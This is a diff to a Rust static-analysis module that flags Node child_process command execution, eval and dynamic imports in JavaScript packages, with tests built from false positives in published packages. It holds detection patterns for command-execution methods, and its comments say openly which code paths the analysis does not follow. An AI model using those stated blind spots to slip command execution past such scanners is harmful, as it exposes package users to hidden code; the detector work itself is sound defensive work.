@@ -13,13 +13,461 @@ use std::path::Path;
 
 use crate::security::{IssueSeverity, SourceCodeIssue};
 
+/// Module specifiers that resolve to Node's `child_process` module.
+const CHILD_PROCESS_MODULES: [&str; 2] = ["child_process", "node:child_process"];
+
+/// `child_process` functions that run a command or a script in a new process.
+const COMMAND_METHODS: [&str; 7] = [
+    "exec",
+    "execSync",
+    "execFile",
+    "execFileSync",
+    "spawn",
+    "spawnSync",
+    "fork",
+];
+
+/// Command methods that are still reported when the receiver cannot be resolved.
+///
+/// `.exec()` is overwhelmingly `RegExp.prototype.exec()` in real code, so it is
+/// only reported once the receiver resolves to `child_process`. `spawn` and
+/// `spawnSync` have no common built-in counterpart, so they keep the original
+/// behaviour of being reported on any receiver that does not look like a regex.
+const UNRESOLVED_REPORTED_METHODS: [&str; 2] = ["spawn", "spawnSync"];
+
+/// Identifiers that behave like CommonJS `require` without being declared.
+const REQUIRE_NAMES: [&str; 3] = ["require", "__require", "__non_webpack_require__"];
+
+/// Placeholder method name for a binding taken from `child_process` under a key
+/// that cannot be computed statically (`const { [k]: run } = cp`).
+const UNKNOWN_METHOD: &str = "*";
+
+/// How many times the binding collector re-walks the program to propagate
+/// aliases that are declared after their first use.
+const MAX_COLLECTOR_PASSES: usize = 3;
+
+fn is_child_process_specifier(specifier: &str) -> bool {
+    CHILD_PROCESS_MODULES.contains(&specifier)
+}
+
+fn is_command_method(name: &str) -> bool {
+    name == UNKNOWN_METHOD || COMMAND_METHODS.contains(&name)
+}
+
 /// Tracks the inferred type of a variable for security analysis
 #[derive(Debug, Clone, PartialEq)]
 enum VarKind {
     /// Variable holds a RegExp value (literal, new RegExp, RegExp.prototype, etc.)
     Regex,
+    /// Variable holds a `require`-like function (`createRequire(...)`, an alias of `require`)
+    Require,
+    /// Variable holds a module loaded with a non-constant specifier (`require(name)`)
+    DynamicModule,
+    /// Variable holds a function taken from `child_process` (`const { exec } = ...`)
+    ChildProcessMethod(String),
     /// Variable holds a child_process module reference
     ChildProcess,
+}
+
+impl VarKind {
+    /// Bindings only move up this ranking. The table is flat (not scope-aware),
+    /// so a name that is bound to `child_process` anywhere in the file stays
+    /// dangerous even if the same name is bound to a regex in another scope.
+    fn rank(&self) -> u8 {
+        match self {
+            VarKind::Regex => 1,
+            VarKind::Require => 2,
+            VarKind::DynamicModule => 3,
+            VarKind::ChildProcessMethod(method) if !is_command_method(method) => 4,
+            VarKind::ChildProcessMethod(_) => 5,
+            VarKind::ChildProcess => 6,
+        }
+    }
+}
+
+/// What an expression evaluates to, as far as the analyzer can tell.
+#[derive(Debug, Clone, PartialEq)]
+enum Origin {
+    Regex,
+    Require,
+    DynamicModule,
+    ChildProcessMethod(String),
+    ChildProcess,
+    Unknown,
+}
+
+impl Origin {
+    fn into_kind(self) -> Option<VarKind> {
+        match self {
+            Origin::Regex => Some(VarKind::Regex),
+            Origin::Require => Some(VarKind::Require),
+            Origin::DynamicModule => Some(VarKind::DynamicModule),
+            Origin::ChildProcessMethod(method) => Some(VarKind::ChildProcessMethod(method)),
+            Origin::ChildProcess => Some(VarKind::ChildProcess),
+            Origin::Unknown => None,
+        }
+    }
+
+    /// The value is a module object whose members may be child_process functions.
+    fn is_module(&self) -> bool {
+        matches!(self, Origin::ChildProcess | Origin::DynamicModule)
+    }
+}
+
+/// Property accessed by a member expression.
+enum PropertyName {
+    Static(String),
+    /// `obj[expr]` where `expr` is not a constant string
+    Dynamic,
+    /// `obj.#private`
+    Private,
+}
+
+/// Evaluate an expression to a constant string, if it is one
+/// (`'a'`, `` `a` ``, `'child' + '_process'`).
+fn const_string(expr: &Expression<'_>) -> Option<String> {
+    match expr.get_inner_expression() {
+        Expression::StringLiteral(lit) => Some(lit.value.as_str().to_string()),
+        Expression::TemplateLiteral(tpl) => tpl.single_quasi().map(|s| s.as_str().to_string()),
+        Expression::BinaryExpression(bin) if bin.operator == BinaryOperator::Addition => {
+            let mut left = const_string(&bin.left)?;
+            left.push_str(&const_string(&bin.right)?);
+            Some(left)
+        }
+        _ => None,
+    }
+}
+
+fn member_property_name(member: &MemberExpression<'_>) -> PropertyName {
+    match member {
+        MemberExpression::StaticMemberExpression(m) => {
+            PropertyName::Static(m.property.name.as_str().to_string())
+        }
+        MemberExpression::ComputedMemberExpression(m) => match const_string(&m.expression) {
+            Some(name) => PropertyName::Static(name),
+            None => PropertyName::Dynamic,
+        },
+        MemberExpression::PrivateFieldExpression(_) => PropertyName::Private,
+    }
+}
+
+/// Classify an expression as producing a regex value
+fn expr_is_regex(expr: &Expression<'_>) -> bool {
+    match expr.get_inner_expression() {
+        // /pattern/
+        Expression::RegExpLiteral(_) => true,
+
+        // new RegExp(...)
+        Expression::NewExpression(new_expr) => {
+            if let Expression::Identifier(ident) = &new_expr.callee {
+                ident.name == "RegExp"
+            } else {
+                false
+            }
+        }
+
+        // RegExp(...) call without new
+        Expression::CallExpression(call_expr) => {
+            if let Expression::Identifier(ident) = &call_expr.callee {
+                if ident.name == "RegExp" {
+                    return true;
+                }
+            }
+            // Methods like String.prototype.match return regex-like objects
+            if let Some(MemberExpression::StaticMemberExpression(static_member)) =
+                call_expr.callee.as_member_expression()
+            {
+                return static_member.property.name == "match";
+            }
+            false
+        }
+
+        // RegExp.prototype or SomethingRegExp.prototype
+        expr => {
+            if let Some(MemberExpression::StaticMemberExpression(static_member)) =
+                expr.as_member_expression()
+            {
+                if static_member.property.name == "prototype" {
+                    if let Expression::Identifier(ident) = &static_member.object {
+                        let name_lower = ident.name.to_lowercase();
+                        return name_lower.contains("regexp") || name_lower.contains("regex");
+                    }
+                }
+            }
+            false
+        }
+    }
+}
+
+/// Name-based heuristic for identifiers the symbol table knows nothing about.
+/// Only used for `spawn`/`spawnSync` on unresolved receivers (legacy behaviour).
+fn looks_like_regex_name(name: &str) -> bool {
+    let name_lower = name.to_lowercase();
+    name_lower.contains("regex")
+        || name_lower.contains("regexp")
+        || name_lower.contains("pattern")
+        || name_lower.contains("match")
+        || name_lower.ends_with("re")
+}
+
+/// Symbol table: variable names mapped to their inferred type.
+///
+/// The table is flat: it ignores scopes and control flow. That is deliberate.
+/// It keeps the analysis cheap on multi-megabyte bundles, and combined with the
+/// monotonic ranking in [`VarKind::rank`] it errs towards reporting.
+#[derive(Debug, Default)]
+struct SymbolTable {
+    vars: HashMap<String, VarKind>,
+}
+
+impl SymbolTable {
+    fn get(&self, name: &str) -> Option<&VarKind> {
+        self.vars.get(name)
+    }
+
+    /// Record a binding. Returns `true` if the table changed.
+    fn bind(&mut self, name: &str, kind: VarKind) -> bool {
+        match self.vars.get(name) {
+            Some(existing) if existing.rank() >= kind.rank() => false,
+            _ => {
+                self.vars.insert(name.to_string(), kind);
+                true
+            }
+        }
+    }
+
+    /// Infer what an expression evaluates to.
+    fn resolve(&self, expr: &Expression<'_>) -> Origin {
+        if expr_is_regex(expr) {
+            return Origin::Regex;
+        }
+
+        match expr.get_inner_expression() {
+            Expression::Identifier(ident) => match self.get(ident.name.as_str()) {
+                Some(VarKind::Regex) => Origin::Regex,
+                Some(VarKind::Require) => Origin::Require,
+                Some(VarKind::DynamicModule) => Origin::DynamicModule,
+                Some(VarKind::ChildProcessMethod(method)) => {
+                    Origin::ChildProcessMethod(method.clone())
+                }
+                Some(VarKind::ChildProcess) => Origin::ChildProcess,
+                None if REQUIRE_NAMES.contains(&ident.name.as_str()) => Origin::Require,
+                None => Origin::Unknown,
+            },
+
+            Expression::CallExpression(call) => {
+                if self.is_create_require(&call.callee) {
+                    return Origin::Require;
+                }
+                self.module_load(call).unwrap_or(Origin::Unknown)
+            }
+
+            // `await import('child_process')`
+            Expression::AwaitExpression(await_expr) => {
+                match await_expr.argument.get_inner_expression() {
+                    Expression::ImportExpression(import) => import_origin(import),
+                    _ => Origin::Unknown,
+                }
+            }
+
+            expr => {
+                let Some(member) = expr.as_member_expression() else {
+                    return Origin::Unknown;
+                };
+                let object = self.resolve(member.object());
+                if !object.is_module() {
+                    return Origin::Unknown;
+                }
+                match member_property_name(member) {
+                    // `(await import('child_process')).default` is the module itself
+                    PropertyName::Static(name) if name == "default" => object,
+                    PropertyName::Static(name) => Origin::ChildProcessMethod(name),
+                    PropertyName::Dynamic => Origin::ChildProcessMethod(UNKNOWN_METHOD.into()),
+                    PropertyName::Private => Origin::Unknown,
+                }
+            }
+        }
+    }
+
+    /// `createRequire(import.meta.url)` / `module.createRequire(...)`
+    fn is_create_require(&self, callee: &Expression<'_>) -> bool {
+        match callee.get_inner_expression() {
+            Expression::Identifier(ident) => ident.name == "createRequire",
+            expr => expr
+                .as_member_expression()
+                .and_then(|m| m.static_property_name())
+                .is_some_and(|name| name == "createRequire"),
+        }
+    }
+
+    /// Whether `callee` loads a CommonJS module.
+    fn is_require_callee(&self, callee: &Expression<'_>) -> bool {
+        if self.resolve(callee) == Origin::Require {
+            return true;
+        }
+        // module.require(...), process.mainModule.require(...)
+        callee
+            .get_inner_expression()
+            .as_member_expression()
+            .and_then(|m| m.static_property_name())
+            .is_some_and(|name| name == "require")
+    }
+
+    /// If `call` loads a module, classify what it loads:
+    /// `Some(ChildProcess)`, `Some(DynamicModule)` for a non-constant specifier,
+    /// `None` for any other module or for calls that do not load modules.
+    fn module_load(&self, call: &CallExpression<'_>) -> Option<Origin> {
+        if !self.is_require_callee(&call.callee) {
+            return None;
+        }
+        let arg = call.arguments.first()?;
+        let Some(arg) = arg.as_expression() else {
+            // require(...args)
+            return Some(Origin::DynamicModule);
+        };
+        match const_string(arg) {
+            Some(specifier) if is_child_process_specifier(&specifier) => Some(Origin::ChildProcess),
+            Some(_) => None,
+            // Bundler module ids (`__require(42)`) are not dynamic specifiers
+            None if matches!(arg.get_inner_expression(), Expression::NumericLiteral(_)) => None,
+            None => Some(Origin::DynamicModule),
+        }
+    }
+}
+
+/// Classify a dynamic `import(...)` expression.
+fn import_origin(import: &ImportExpression<'_>) -> Origin {
+    match const_string(&import.source) {
+        Some(specifier) if is_child_process_specifier(&specifier) => Origin::ChildProcess,
+        Some(_) => Origin::Unknown,
+        None => Origin::DynamicModule,
+    }
+}
+
+/// First pass: walks the whole program and fills the symbol table, so that
+/// the detection pass sees bindings regardless of declaration order
+/// (hoisted functions, bundles that define helpers after their use).
+#[derive(Debug, Default)]
+struct BindingCollector {
+    tracked_vars: SymbolTable,
+    changed: bool,
+    /// The file loads child_process, or a module with a non-constant specifier.
+    loads_command_module: bool,
+}
+
+impl BindingCollector {
+    fn bind(&mut self, name: &str, kind: VarKind) {
+        if self.tracked_vars.bind(name, kind) {
+            self.changed = true;
+        }
+    }
+
+    /// Bind every name in `pattern` to the value `origin` it is destructured from.
+    fn bind_pattern(&mut self, pattern: &BindingPattern<'_>, origin: Origin) {
+        match pattern {
+            BindingPattern::BindingIdentifier(ident) => {
+                if let Some(kind) = origin.into_kind() {
+                    self.bind(ident.name.as_str(), kind);
+                }
+            }
+            BindingPattern::ObjectPattern(obj) if origin.is_module() => {
+                for prop in &obj.properties {
+                    let method = prop
+                        .key
+                        .static_name()
+                        .map(|name| name.to_string())
+                        .unwrap_or_else(|| UNKNOWN_METHOD.to_string());
+                    self.bind_pattern(&prop.value, Origin::ChildProcessMethod(method));
+                }
+                if let Some(rest) = &obj.rest {
+                    self.bind_pattern(&rest.argument, origin);
+                }
+            }
+            // `{ exec = fallback }`
+            BindingPattern::AssignmentPattern(assign) => self.bind_pattern(&assign.left, origin),
+            _ => {}
+        }
+    }
+}
+
+impl<'a> Visit<'a> for BindingCollector {
+    fn visit_variable_declarator(&mut self, decl: &VariableDeclarator<'a>) {
+        if let Some(init) = &decl.init {
+            let origin = self.tracked_vars.resolve(init);
+            self.bind_pattern(&decl.id, origin);
+        }
+        walk::walk_variable_declarator(self, decl);
+    }
+
+    // Track reassignments: x = /pattern/, x = require('child_process'), ...
+    fn visit_assignment_expression(&mut self, expr: &AssignmentExpression<'a>) {
+        if expr.operator.is_assign() || expr.operator.is_logical() {
+            if let AssignmentTarget::AssignmentTargetIdentifier(ident) = &expr.left {
+                if let Some(kind) = self.tracked_vars.resolve(&expr.right).into_kind() {
+                    self.bind(ident.name.as_str(), kind);
+                }
+            }
+        }
+        walk::walk_assignment_expression(self, expr);
+    }
+
+    fn visit_call_expression(&mut self, expr: &CallExpression<'a>) {
+        if self.tracked_vars.module_load(expr).is_some() {
+            self.loads_command_module = true;
+        }
+        walk::walk_call_expression(self, expr);
+    }
+
+    fn visit_import_expression(&mut self, expr: &ImportExpression<'a>) {
+        if import_origin(expr).is_module() {
+            self.loads_command_module = true;
+        }
+        walk::walk_import_expression(self, expr);
+    }
+
+    fn visit_import_declaration(&mut self, decl: &ImportDeclaration<'a>) {
+        if !decl.import_kind.is_type() && is_child_process_specifier(decl.source.value.as_str()) {
+            self.loads_command_module = true;
+            for specifier in decl.specifiers.iter().flatten() {
+                match specifier {
+                    // import { exec } / import { exec as run }
+                    ImportDeclarationSpecifier::ImportSpecifier(spec) => {
+                        if spec.import_kind.is_type() {
+                            continue;
+                        }
+                        let imported = spec.imported.name();
+                        let kind = if imported == "default" {
+                            VarKind::ChildProcess
+                        } else {
+                            VarKind::ChildProcessMethod(imported.as_str().to_string())
+                        };
+                        self.bind(spec.local.name.as_str(), kind);
+                    }
+                    // import cp from / import * as cp from
+                    ImportDeclarationSpecifier::ImportDefaultSpecifier(spec) => {
+                        self.bind(spec.local.name.as_str(), VarKind::ChildProcess);
+                    }
+                    ImportDeclarationSpecifier::ImportNamespaceSpecifier(spec) => {
+                        self.bind(spec.local.name.as_str(), VarKind::ChildProcess);
+                    }
+                }
+            }
+        }
+        walk::walk_import_declaration(self, decl);
+    }
+
+    // TypeScript: import cp = require('child_process')
+    fn visit_ts_import_equals_declaration(&mut self, decl: &TSImportEqualsDeclaration<'a>) {
+        if let TSModuleReference::ExternalModuleReference(ext) = &decl.module_reference {
+            if !decl.import_kind.is_type()
+                && is_child_process_specifier(ext.expression.value.as_str())
+            {
+                self.loads_command_module = true;
+                self.bind(decl.id.name.as_str(), VarKind::ChildProcess);
+            }
+        }
+        walk::walk_ts_import_equals_declaration(self, decl);
+    }
 }
 
 /// Security-focused AST visitor
@@ -28,7 +476,10 @@ pub struct SecurityVisitor<'a> {
     pub filepath: String,
     source_text: &'a str,
     /// Symbol table: tracks variable names to their inferred type
-    tracked_vars: HashMap<String, VarKind>,
+    tracked_vars: SymbolTable,
+    /// Whether the file loads child_process (or a dynamically named module).
+    /// Unresolved `.exec()`-style calls are only surfaced, as `Info`, in such files.
+    loads_command_module: bool,
 }
 
 impl<'a> SecurityVisitor<'a> {
@@ -37,8 +488,24 @@ impl<'a> SecurityVisitor<'a> {
             issues: Vec::new(),
             filepath,
             source_text,
-            tracked_vars: HashMap::new(),
+            tracked_vars: SymbolTable::default(),
+            loads_command_module: false,
         }
+    }
+
+    /// Analyze a parsed program: collect bindings first, then detect.
+    pub fn analyze(&mut self, program: &Program<'a>) {
+        let mut collector = BindingCollector::default();
+        for _ in 0..MAX_COLLECTOR_PASSES {
+            collector.changed = false;
+            collector.visit_program(program);
+            if !collector.changed {
+                break;
+            }
+        }
+        self.tracked_vars = collector.tracked_vars;
+        self.loads_command_module = collector.loads_command_module;
+        self.visit_program(program);
     }
 
     fn add_issue(
@@ -74,140 +541,137 @@ impl<'a> SecurityVisitor<'a> {
         self.source_text.get(start..end).unwrap_or("").to_string()
     }
 
-    /// Classify an expression as producing a regex value
-    fn expr_is_regex(&self, expr: &Expression<'a>) -> bool {
-        match expr {
-            // /pattern/
-            Expression::RegExpLiteral(_) => true,
-
-            // new RegExp(...)
-            Expression::NewExpression(new_expr) => {
-                if let Expression::Identifier(ident) = &new_expr.callee {
-                    ident.name == "RegExp"
-                } else {
-                    false
-                }
-            }
-
-            // RegExp(...) call without new
-            Expression::CallExpression(call_expr) => {
-                if let Expression::Identifier(ident) = &call_expr.callee {
-                    if ident.name == "RegExp" {
-                        return true;
-                    }
-                }
-                // Methods like String.prototype.match return regex-like objects
-                if let Some(MemberExpression::StaticMemberExpression(static_member)) =
-                    call_expr.callee.as_member_expression()
-                {
-                    return static_member.property.name == "match";
-                }
-                false
-            }
-
-            // RegExp.prototype or SomethingRegExp.prototype
-            _ => {
-                if let Some(MemberExpression::StaticMemberExpression(static_member)) =
-                    expr.as_member_expression()
-                {
-                    if static_member.property.name == "prototype" {
-                        if let Expression::Identifier(ident) = &static_member.object {
-                            let name_lower = ident.name.to_lowercase();
-                            return name_lower.contains("regexp") || name_lower.contains("regex");
-                        }
-                    }
-                }
-                false
-            }
-        }
+    fn report_command_execution(&mut self, span: oxc_span::Span, description: String) {
+        let line = self.get_line_number(span.start);
+        let snippet = self.get_code_snippet(span.start, span.size());
+        self.add_issue(
+            line,
+            "command_execution".to_string(),
+            description,
+            IssueSeverity::Critical,
+            Some(snippet),
+        );
     }
 
-    /// Check if an expression is in a RegExp context (safe to call .exec() on)
-    fn is_regex_context(&self, expr: &Expression<'a>) -> bool {
-        // Direct expression check (literal, new RegExp, etc.)
-        if self.expr_is_regex(expr) {
-            return true;
+    /// A command-like method on a receiver that could not be resolved.
+    ///
+    /// Choice: report it as `Info` only in files that load child_process (or a
+    /// dynamically named module), and report nothing elsewhere. `Info` findings
+    /// carry no weight in the risk score, so this never raises the package
+    /// risk level. In files that never load child_process the receiver is
+    /// almost always a RegExp (`/re/.exec`, `obj.re.exec`, a parameter), and an
+    /// `Info` on every such call would bury real findings in noise. In files
+    /// that do load child_process the module may reach the call through a
+    /// parameter, an object property or a return value that the flat symbol
+    /// table does not follow; the `child_process_import` warning already marks
+    /// the file, and the `Info` lines point the reviewer at the candidate calls.
+    fn report_unresolved_command(&mut self, span: oxc_span::Span, method: &str) {
+        if !self.loads_command_module {
+            return;
         }
-
-        // Identifier: consult symbol table first, then fall back to name heuristic
-        if let Expression::Identifier(ident) = expr {
-            // Authoritative: symbol table says it's a regex
-            if self.tracked_vars.get(ident.name.as_str()) == Some(&VarKind::Regex) {
-                return true;
-            }
-            // Authoritative: symbol table says it's child_process → NOT regex
-            if self.tracked_vars.get(ident.name.as_str()) == Some(&VarKind::ChildProcess) {
-                return false;
-            }
-            // Fallback: name-based heuristic for variables not in the table
-            let name_lower = ident.name.to_lowercase();
-            return name_lower.contains("regex")
-                || name_lower.contains("regexp")
-                || name_lower.contains("pattern")
-                || name_lower.contains("match")
-                || name_lower.ends_with("re");
-        }
-
-        false
+        let line = self.get_line_number(span.start);
+        let snippet = self.get_code_snippet(span.start, span.size());
+        self.add_issue(
+            line,
+            "possible_command_execution".to_string(),
+            format!(
+                "'{}' called on a value that could not be traced to child_process, in a file that loads child_process",
+                method
+            ),
+            IssueSeverity::Info,
+            Some(snippet),
+        );
     }
 
-    /// Check if a require() call imports child_process
-    fn is_child_process_require(call: &CallExpression<'a>) -> bool {
-        if let Expression::Identifier(ident) = &call.callee {
-            if ident.name == "require" {
-                if let Some(Argument::StringLiteral(lit)) = call.arguments.first() {
-                    return lit.value == "child_process";
-                }
-            }
-        }
-        false
-    }
-
-    /// Extract the binding name from a simple declarator (e.g. `const x = ...`)
-    fn binding_name(decl: &VariableDeclarator<'a>) -> Option<String> {
-        if let BindingPattern::BindingIdentifier(binding_ident) = &decl.id {
-            Some(binding_ident.name.to_string())
-        } else {
-            None
-        }
+    fn report_child_process_import(&mut self, span: oxc_span::Span) {
+        let line = self.get_line_number(span.start);
+        let snippet = self.get_code_snippet(span.start, span.size());
+        self.add_issue(
+            line,
+            "child_process_import".to_string(),
+            "child_process module imported - can execute system commands".to_string(),
+            IssueSeverity::Warning,
+            Some(snippet),
+        );
     }
 }
 
 impl<'a> Visit<'a> for SecurityVisitor<'a> {
-    // Detect command execution (but not RegExp.exec)
+    // Detect command execution on child_process (but not RegExp.prototype.exec)
     fn visit_member_expression(&mut self, expr: &MemberExpression<'a>) {
-        if let MemberExpression::StaticMemberExpression(static_expr) = expr {
-            let property_name = static_expr.property.name.as_str();
+        let span = match expr {
+            MemberExpression::ComputedMemberExpression(m) => m.span,
+            MemberExpression::StaticMemberExpression(m) => m.span,
+            MemberExpression::PrivateFieldExpression(m) => m.span,
+        };
+        let receiver = self.tracked_vars.resolve(expr.object());
 
-            // Check for dangerous methods
-            let dangerous_methods = ["exec", "execSync", "spawn", "spawnSync"];
-            if dangerous_methods.contains(&property_name) {
-                // Check if this is a RegExp.exec() call (safe) vs child_process.exec() (dangerous)
-                let is_regex_exec = self.is_regex_context(&static_expr.object);
-
-                if !is_regex_exec {
-                    let line = self.get_line_number(static_expr.span.start);
-                    let snippet =
-                        self.get_code_snippet(static_expr.span.start, static_expr.span.size());
-
-                    self.add_issue(
-                        line,
-                        "command_execution".to_string(),
-                        format!("Command execution method '{}' detected", property_name),
-                        IssueSeverity::Critical,
-                        Some(snippet),
+        match (member_property_name(expr), &receiver) {
+            (PropertyName::Static(method), Origin::ChildProcess) if is_command_method(&method) => {
+                self.report_command_execution(
+                    span,
+                    format!("Command execution method '{}' detected", method),
+                );
+            }
+            (PropertyName::Dynamic, Origin::ChildProcess) => {
+                self.report_command_execution(
+                    span,
+                    "Dynamic method access on child_process - command execution cannot be ruled out"
+                        .to_string(),
+                );
+            }
+            (PropertyName::Static(method), Origin::DynamicModule) if is_command_method(&method) => {
+                self.report_command_execution(
+                    span,
+                    format!(
+                        "Command execution method '{}' called on a dynamically required module",
+                        method
+                    ),
+                );
+            }
+            (PropertyName::Static(_), Origin::Regex) => {}
+            (PropertyName::Static(method), _) if is_command_method(&method) => {
+                let regex_like_name = matches!(
+                    expr.object().get_inner_expression(),
+                    Expression::Identifier(ident) if looks_like_regex_name(ident.name.as_str())
+                );
+                if regex_like_name {
+                    // `queryRE.exec(s)`, `pattern.exec(s)`: treated as a regex
+                } else if UNRESOLVED_REPORTED_METHODS.contains(&method.as_str()) {
+                    self.report_command_execution(
+                        span,
+                        format!("Command execution method '{}' detected", method),
                     );
+                } else {
+                    self.report_unresolved_command(span, &method);
                 }
             }
+            _ => {}
         }
 
         walk::walk_member_expression(self, expr);
     }
 
-    // Detect eval() calls
+    // Detect uses of functions taken from child_process (`const { exec } = ...`)
+    fn visit_identifier_reference(&mut self, ident: &IdentifierReference<'a>) {
+        if let Some(VarKind::ChildProcessMethod(method)) =
+            self.tracked_vars.get(ident.name.as_str())
+        {
+            if is_command_method(method) {
+                let description = if method == UNKNOWN_METHOD {
+                    "Function taken from child_process under a computed name - command execution cannot be ruled out".to_string()
+                } else {
+                    format!("Command execution method '{}' detected", method)
+                };
+                self.report_command_execution(ident.span, description);
+            }
+        }
+    }
+
+    // Detect eval() calls and child_process loads
     fn visit_call_expression(&mut self, expr: &CallExpression<'a>) {
-        // Check if callee is an identifier named "eval"
         if let Expression::Identifier(ident) = &expr.callee {
+            // Check if callee is an identifier named "eval"
             if ident.name == "eval" {
                 let line = self.get_line_number(expr.span.start);
                 let snippet = self.get_code_snippet(expr.span.start, expr.span.size());
@@ -220,29 +684,82 @@ impl<'a> Visit<'a> for SecurityVisitor<'a> {
                     Some(snippet),
                 );
             }
+
+            // Bare exec(...) whose binding could not be traced to child_process
+            if is_command_method(ident.name.as_str())
+                && self.tracked_vars.get(&ident.name).is_none()
+            {
+                let name = ident.name.as_str().to_string();
+                self.report_unresolved_command(ident.span, &name);
+            }
+        }
+
+        if self.tracked_vars.module_load(expr) == Some(Origin::ChildProcess) {
+            self.report_child_process_import(expr.span);
         }
 
         // Continue visiting child nodes
         walk::walk_call_expression(self, expr);
     }
 
-    // Detect dynamic require() calls
+    // Detect dynamic import() calls
     fn visit_import_expression(&mut self, expr: &ImportExpression<'a>) {
-        // Check if the source is not a string literal (dynamic import)
-        if !matches!(&expr.source, Expression::StringLiteral(_)) {
-            let line = self.get_line_number(expr.span.start);
-            let snippet = self.get_code_snippet(expr.span.start, expr.span.size());
+        match import_origin(expr) {
+            Origin::ChildProcess => self.report_child_process_import(expr.span),
+            Origin::DynamicModule => {
+                let line = self.get_line_number(expr.span.start);
+                let snippet = self.get_code_snippet(expr.span.start, expr.span.size());
 
-            self.add_issue(
-                line,
-                "dynamic_import".to_string(),
-                "Dynamic import with non-literal path - potential security risk".to_string(),
-                IssueSeverity::Warning,
-                Some(snippet),
-            );
+                self.add_issue(
+                    line,
+                    "dynamic_import".to_string(),
+                    "Dynamic import with non-literal path - potential security risk".to_string(),
+                    IssueSeverity::Warning,
+                    Some(snippet),
+                );
+            }
+            _ => {}
         }
 
         walk::walk_import_expression(self, expr);
+    }
+
+    // Static ESM imports of child_process
+    fn visit_import_declaration(&mut self, decl: &ImportDeclaration<'a>) {
+        if !decl.import_kind.is_type() && is_child_process_specifier(decl.source.value.as_str()) {
+            self.report_child_process_import(decl.span);
+        }
+        walk::walk_import_declaration(self, decl);
+    }
+
+    // Re-exports: export { exec } from 'child_process'
+    fn visit_export_named_declaration(&mut self, decl: &ExportNamedDeclaration<'a>) {
+        if let Some(source) = &decl.source {
+            if !decl.export_kind.is_type() && is_child_process_specifier(source.value.as_str()) {
+                self.report_child_process_import(decl.span);
+            }
+        }
+        walk::walk_export_named_declaration(self, decl);
+    }
+
+    // Re-exports: export * from 'child_process'
+    fn visit_export_all_declaration(&mut self, decl: &ExportAllDeclaration<'a>) {
+        if !decl.export_kind.is_type() && is_child_process_specifier(decl.source.value.as_str()) {
+            self.report_child_process_import(decl.span);
+        }
+        walk::walk_export_all_declaration(self, decl);
+    }
+
+    // TypeScript: import cp = require('child_process')
+    fn visit_ts_import_equals_declaration(&mut self, decl: &TSImportEqualsDeclaration<'a>) {
+        if let TSModuleReference::ExternalModuleReference(ext) = &decl.module_reference {
+            if !decl.import_kind.is_type()
+                && is_child_process_specifier(ext.expression.value.as_str())
+            {
+                self.report_child_process_import(decl.span);
+            }
+        }
+        walk::walk_ts_import_equals_declaration(self, decl);
     }
 
     // Detect new Function() calls
@@ -264,62 +781,6 @@ impl<'a> Visit<'a> for SecurityVisitor<'a> {
         }
 
         walk::walk_new_expression(self, expr);
-    }
-
-    // Track variable declarations and detect child_process imports
-    fn visit_variable_declarator(&mut self, decl: &VariableDeclarator<'a>) {
-        if let Some(init) = &decl.init {
-            // --- Track regex values ---
-            if self.expr_is_regex(init) {
-                if let Some(name) = Self::binding_name(decl) {
-                    self.tracked_vars.insert(name, VarKind::Regex);
-                }
-            }
-
-            // --- Track child_process require ---
-            if let Expression::CallExpression(call) = init {
-                if Self::is_child_process_require(call) {
-                    let line = self.get_line_number(decl.span.start);
-
-                    // Simple binding: const cp = require('child_process')
-                    if let Some(name) = Self::binding_name(decl) {
-                        self.tracked_vars.insert(name, VarKind::ChildProcess);
-                    }
-
-                    // Destructured binding: const {exec, spawn} = require('child_process')
-                    if let BindingPattern::ObjectPattern(obj_pat) = &decl.id {
-                        for prop in &obj_pat.properties {
-                            if let BindingPattern::BindingIdentifier(binding_ident) = &prop.value {
-                                self.tracked_vars
-                                    .insert(binding_ident.name.to_string(), VarKind::ChildProcess);
-                            }
-                        }
-                    }
-
-                    self.add_issue(
-                        line,
-                        "child_process_import".to_string(),
-                        "child_process module imported - can execute system commands".to_string(),
-                        IssueSeverity::Warning,
-                        Some("require('child_process')".to_string()),
-                    );
-                }
-            }
-        }
-
-        walk::walk_variable_declarator(self, decl);
-    }
-
-    // Track reassignments: x = /pattern/ or x = new RegExp(...)
-    fn visit_assignment_expression(&mut self, expr: &AssignmentExpression<'a>) {
-        if let AssignmentTarget::AssignmentTargetIdentifier(ident) = &expr.left {
-            if self.expr_is_regex(&expr.right) {
-                self.tracked_vars
-                    .insert(ident.name.to_string(), VarKind::Regex);
-            }
-        }
-
-        walk::walk_assignment_expression(self, expr);
     }
 }
 
@@ -362,7 +823,7 @@ pub fn analyze_js_source(source_text: &str, filepath: String) -> Result<Vec<Sour
 
     // Create visitor and analyze
     let mut visitor = SecurityVisitor::new(filepath, source_text);
-    visitor.visit_program(&program);
+    visitor.analyze(&program);
 
     Ok(visitor.issues)
 }
@@ -671,6 +1132,285 @@ mod tests {
         assert!(
             !issues.iter().any(|i| i.issue_type == "command_execution"),
             "Multiple regex variables should all be safe"
+        );
+    }
+
+    // --- Helpers for the receiver-resolution tests ---
+
+    fn issues_of(code: &str, path: &str) -> Vec<SourceCodeIssue> {
+        analyze_js_source(code, path.to_string()).unwrap()
+    }
+
+    fn count_type(issues: &[SourceCodeIssue], issue_type: &str) -> usize {
+        issues.iter().filter(|i| i.issue_type == issue_type).count()
+    }
+
+    fn assert_no_findings(code: &str, path: &str) {
+        let issues = issues_of(code, path);
+        assert!(issues.is_empty(), "expected no findings, got {:?}", issues);
+    }
+
+    fn assert_command_execution(code: &str, path: &str, expected: usize) {
+        let issues = issues_of(code, path);
+        let found: Vec<_> = issues
+            .iter()
+            .filter(|i| i.issue_type == "command_execution")
+            .collect();
+        assert_eq!(found.len(), expected, "issues: {:?}", issues);
+        assert!(found.iter().all(|i| i.severity == IssueSeverity::Critical));
+    }
+
+    // --- False positives observed in published packages ---
+
+    #[test]
+    fn fp_parenthesized_regex_literal_receiver() {
+        // diff@9.0.0 libesm/patch/parse.js
+        assert_no_findings(
+            "const copyToMatch = (/^copy to (.*)/).exec(extLine);",
+            "parse.js",
+        );
+    }
+
+    #[test]
+    fn fp_member_expression_receiver() {
+        // astro image-size/types/svg.js: object of regexes, declared or not
+        assert_no_findings(
+            r#"
+            const extractorRegExps = { width: /\swidth=(['"])([^%]+?)\1/ };
+            const width = extractorRegExps.width.exec(root);
+            const height = other.regexes.height.exec(root);
+            "#,
+            "svg.js",
+        );
+    }
+
+    #[test]
+    fn fp_minified_parameter_or_helper_receiver() {
+        // ultrahtml dist/selector.js: minified, receiver is a parameter or the
+        // return value of a helper that builds a RegExp
+        assert_no_findings(
+            r#"
